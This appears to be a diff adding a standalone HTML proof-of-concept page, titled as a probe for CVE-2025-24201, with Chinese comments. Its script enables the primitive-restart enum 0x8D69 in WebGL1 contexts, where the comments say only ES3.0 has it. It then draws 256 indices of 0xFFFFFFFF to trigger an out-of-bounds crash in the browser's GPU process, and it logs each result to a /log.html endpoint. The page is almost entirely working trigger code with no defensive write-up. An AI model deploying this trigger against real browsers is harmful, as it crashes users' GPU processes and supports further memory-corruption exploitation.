@@ -1,0 +1,112 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>prim restart probe</title>
+<style>
+body{margin:0;padding:12px;font:13px/1.6 ui-monospace,Menlo,monospace;background:#0b0d10;color:#d6dae0}
+.big{font-size:17px;font-weight:700;margin-bottom:8px}
+.ok{color:#4ade80}.warn{color:#fbbf24}.err{color:#f87171}.dim{color:#6b7280}.hl{color:#93c5fd}
+.box{background:#14181d;border:1px solid #232a32;border-radius:8px;padding:10px;margin-bottom:10px;white-space:pre-wrap;word-break:break-all;font-size:12px}
+</style></head>
+<body>
+<div class="box"><div class="big">CVE-2025-24201 probe</div><div class="dim" id="env"></div></div>
+<div class="box" id="out">running...</div>
+<script>
+(function(){
+'use strict';
+var out=document.getElementById('out'), env=document.getElementById('env');
+var L=[];
+function say(s,c){L.push([s,c||'dim']); if(L.length>60)L.shift(); out.innerHTML='';
+  L.forEach(function(x){var d=document.createElement('div'); d.className=x[1]; d.textContent=x[0]; out.appendChild(d);});}
+function rep(k,v){try{var x=new XMLHttpRequest();
+  x.open('GET','/log.html?id='+encodeURIComponent(k)+'&text='+encodeURIComponent(String(v).slice(0,900)),true); x.send(null);}catch(e){}}
+
+env.textContent=navigator.userAgent.slice(0,80);
+rep('PR-env','UA='+navigator.userAgent.slice(0,80));
+
+var PRIMITIVE_RESTART_FIXED_INDEX = 0x8D69;
+
+function run(){
+  say('=== CVE-2025-24201 probe ===','hl');
+
+  /* --- WebGL1 上下文 --- */
+  var c1=document.createElement('canvas'); c1.width=64; c1.height=64;
+  var g1=c1.getContext('webgl',{antialias:false,preserveDrawingBuffer:true});
+  if(!g1){ say('webgl1 NULL','err'); rep('PR-err','no webgl1'); return; }
+  say('webgl1 context ok','ok');
+
+  /* 清掉遗留错误 */
+  while(g1.getError()!==0){}
+
+  /* 关键：在 WebGL1 里 enable primitive restart（ES3.0 才有的枚举） */
+  g1.enable(PRIMITIVE_RESTART_FIXED_INDEX);
+  var e1=g1.getError();
+  say('g1.enable(0x8D69) -> err='+(e1===0?'0 (ACCEPTED)':'0x'+e1.toString(16)), e1===0?'ok':'warn');
+  rep('PR-wgl1-enable','err=0x'+e1.toString(16));
+
+  /* 再 disable 一次，看是否也能通过 */
+  g1.disable(PRIMITIVE_RESTART_FIXED_INDEX);
+  var e2=g1.getError();
+  say('g1.disable(0x8D69) -> err='+(e2===0?'0 (ACCEPTED)':'0x'+e2.toString(16)), e2===0?'ok':'warn');
+  rep('PR-wgl1-disable','err=0x'+e2.toString(16));
+
+  /* --- WebGL2 对照 --- */
+  var c2=document.createElement('canvas'); c2.width=64; c2.height=64;
+  var g2=c2.getContext('webgl2',{antialias:false,preserveDrawingBuffer:true});
+  if(g2){
+    while(g2.getError()!==0){}
+    g2.disable(PRIMITIVE_RESTART_FIXED_INDEX);
+    var e3=g2.getError();
+    say('g2.disable(0x8D69) -> err='+(e3===0?'0':'0x'+e3.toString(16)), 'dim');
+    rep('PR-wgl2-disable','err=0x'+e3.toString(16));
+  }
+
+  /* --- 实际触发：用 0xFFFFFFFF 索引做 drawElements --- */
+  function trigger(g, tag){
+    var vs=[[-1,-1],[1,-1],[0,1]];
+    var vb=g.createBuffer();
+    g.bindBuffer(g.ARRAY_BUFFER, vb);
+    g.bufferData(g.ARRAY_BUFFER, new Float32Array([-1,-1, 1,-1, 0,1]), g.STATIC_DRAW);
+
+    var vsrc='attribute vec2 p; void main(){ gl_Position=vec4(p,0.0,1.0); }';
+    var fsrc='void main(){ gl_FragColor=vec4(1.0,0.0,0.0,1.0); }';
+    function sh(t,s){ var sh=g.createShader(t); g.shaderSource(sh,s); g.compileShader(sh);
+      if(!g.getShaderParameter(sh,g.COMPILE_STATUS)) say(tag+' shader fail: '+g.getShaderInfoLog(sh),'err'); return sh; }
+    var prog=g.createProgram(); g.attachShader(prog,sh(g.VERTEX_SHADER,vsrc));
+    g.attachShader(prog,sh(g.FRAGMENT_SHADER,fsrc)); g.linkProgram(prog);
+    if(!g.getProgramParameter(prog,g.LINK_STATUS)){ say(tag+' link fail','err'); return; }
+    g.useProgram(prog);
+    var loc=g.getAttribLocation(prog,'p');
+    g.enableVertexAttribArray(loc);
+    g.vertexAttribPointer(loc,2,g.FLOAT,false,0,0);
+
+    /* 索引缓冲：全是 0xFFFFFFFF（primitive restart index） */
+    var n=256;
+    var idx=new Uint32Array(n);
+    for(var i=0;i<n;i++) idx[i]=0xFFFFFFFF;
+    var ib=g.createBuffer();
+    g.bindBuffer(g.ELEMENT_ARRAY_BUFFER, ib);
+    g.bufferData(g.ELEMENT_ARRAY_BUFFER, idx, g.STATIC_DRAW);
+
+    while(g.getError()!==0){}
+    g.enable(PRIMITIVE_RESTART_FIXED_INDEX);
+    g.drawElements(g.TRIANGLES, n, g.UNSIGNED_INT, 0);
+    g.finish();
+    var e=g.getError();
+    say(tag+' drawElements(0xFFFFFFFF x'+n+') err='+(e===0?'0':('0x'+e.toString(16))), e===0?'ok':'warn');
+    rep('PR-draw-'+tag,'err=0x'+e.toString(16));
+  }
+
+  try{ trigger(g1,'wgl1'); }catch(e){ say('wgl1 trigger threw '+e.message,'err'); }
+  try{ trigger(g2,'wgl2'); }catch(e){ say('wgl2 trigger threw '+e.message,'err'); }
+
+  say('');
+  say('若 GPU 进程因 OOB 崩溃，本页会白屏/重载 —— 那就是 hit','hl');
+  rep('PR-done','finished');
+}
+
+setTimeout(run, 700);
+})();
+</script>
+</body>
+</html>
